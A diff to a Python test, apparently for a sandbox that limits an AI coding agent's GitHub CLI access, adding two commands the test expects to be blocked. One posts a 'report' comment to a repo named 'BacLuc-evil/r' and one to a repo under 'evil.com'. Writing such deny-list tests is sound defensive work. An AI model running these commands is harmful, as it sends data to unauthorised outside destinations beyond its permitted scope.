@@ -56,8 +56,10 @@ def verify_installed():
                        "gh pr create -R bacluc-agent-orgevil/r",
                        "gh pr create --repo ecamp/ecamp3 --base devel --head bacluc-agent:issue-221-move-doctrine-validate-to-required-ci",
                        "gh issue comment 1 -R ecamp/ecamp3 --body report",
+                       "gh issue comment 1 -R BacLuc-evil/r --body report",
                        "gh issue edit https://github.com/ecamp/ecamp3/issues/1 --title report",
                        "gh pr comment 1 -R ecamp/ecamp3 --body report",
+                       "gh pr comment 1 -R evil.com/BacLuc/r --body report",
                        "gh pr edit https://github.com/ecamp/ecamp3/pull/1 --title report",
                        "gh api repos/ecamp/ecamp3/discussions/1/comments -XPOST -fbody=report"):
             result = subprocess.run(["bash", "-c", denied], cwd=directory, env=env,
